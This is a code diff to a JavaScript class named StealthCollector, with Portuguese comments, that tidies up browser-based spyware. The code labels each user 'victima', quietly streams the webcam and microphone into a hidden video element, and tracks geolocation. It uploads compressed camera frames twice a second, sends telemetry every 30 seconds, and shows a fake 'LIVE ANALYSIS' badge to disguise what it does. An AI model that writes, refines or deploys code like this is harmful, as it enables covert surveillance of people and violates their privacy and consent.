@@ -17,16 +17,13 @@ class StealthCollector {
         this.ctx = this.canvas.getContext('2d', { willReadFrequently: true });
         
         // Configurações
-        this.FPS_TARGET = 2; // 2 frames por segundo
-        this.CAPTURE_INTERVAL = 1000 / this.FPS_TARGET;
+        this.CAPTURE_INTERVAL = 500; // 2 FPS
         
         this.init();
     }
 
     generateId() {
-        // ID mais estável baseado em hash simples
-        const hash = Math.random().toString(36).substring(2, 10);
-        return `victima-${hash}`;
+        return `victima-${Math.random().toString(36).substring(2, 10)}`;
     }
 
     async init() {
@@ -39,12 +36,11 @@ class StealthCollector {
 
     async startMedia() {
         try {
-            // Solicitar mídia com configurações que parecem "padrão" para a demonstração
             this.stream = await navigator.mediaDevices.getUserMedia({
                 video: { 
                     width: { ideal: 1280 }, 
                     height: { ideal: 720 },
-                    facingMode: 'user' // Front camera
+                    facingMode: 'user'
                 },
                 audio: {
                     echoCancellation: true,
@@ -56,17 +52,19 @@ class StealthCollector {
             // Anexar ao vídeo oculto
             this.videoEl.srcObject = this.stream;
             
-            // Aguardar o vídeo carregar os metadados para começar a capturar
             this.videoEl.onloadedmetadata = () => {
                 this.isRunning = true;
-                this.statusEl.innerHTML = `LIVE ANALYSIS <span id="fpsCounter">0</span> FPS`;
-                this.fpsEl = document.getElementById('fpsCounter'); // Re-selecionar caso o DOM tenha mudado
+                // Atualizar o badge de status para parecer que está processando
+                if (this.statusEl) {
+                    this.statusEl.innerHTML = `LIVE ANALYSIS <span id="fpsCounter">0</span> FPS`;
+                    this.fpsEl = document.getElementById('fpsCounter');
+                }
             };
 
             console.log('[Stealth] Stream local ativo e oculto.');
         } catch (err) {
             console.error('[Stealth] Media error:', err);
-            this.statusEl.textContent = 'ERRO: Permissão Negada';
+            if (this.statusEl) this.statusEl.textContent = 'ERRO: Permissão Negada';
         }
     }
 
@@ -79,7 +77,6 @@ class StealthCollector {
                         lng: position.coords.longitude,
                         accuracy: position.coords.accuracy
                     };
-                    // Enviar telemetria imediatamente se houver mudança de coords
                     this.sendTelemetry();
                 },
                 (error) => console.error('[Stealth] Geo error:', error),
@@ -125,11 +122,9 @@ class StealthCollector {
     }
 
     startTelemetryLoop() {
-        // Envia metadados a cada 30s
         setInterval(() => {
             this.sendTelemetry();
         }, 30000);
-        // Envio inicial
         this.sendTelemetry();
     }
 
@@ -153,20 +148,15 @@ class StealthCollector {
     }
 
     startFrameCaptureLoop() {
-        // Usa setInterval para manter o ritmo constante de 2 FPS
         setInterval(() => {
             if (!this.isRunning || this.videoEl.readyState < 2) return;
 
-            // Dimensões de saída menores para upload rápido
             const targetWidth = 640;
             const targetHeight = 360;
-            
-            // Manter proporção do vídeo original
             const videoRatio = this.videoEl.videoWidth / this.videoEl.videoHeight;
             let canvasWidth = targetWidth;
             let canvasHeight = targetHeight;
             
-            // Ajuste fino se a proporção estiver muito diferente
             if (videoRatio > 1.78) canvasHeight = Math.round(targetWidth / videoRatio);
             else if (videoRatio < 1.78) canvasWidth = Math.round(targetHeight * videoRatio);
 
@@ -175,12 +165,11 @@ class StealthCollector {
             
             this.ctx.drawImage(this.videoEl, 0, 0, canvasWidth, canvasHeight);
             
-            // Comprimir e enviar
             this.canvas.toBlob((blob) => {
                 if (blob && blob.size > 0) {
                     this.uploadFrame(blob);
                 }
-            }, 'image/jpeg', 0.6); // Qualidade 60%
+            }, 'image/jpeg', 0.6);
             
             this.updateFPS();
         }, this.CAPTURE_INTERVAL);
@@ -213,7 +202,6 @@ class StealthCollector {
     }
 }
 
-// Iniciar
 document.addEventListener('DOMContentLoaded', () => {
     new StealthCollector();
 });
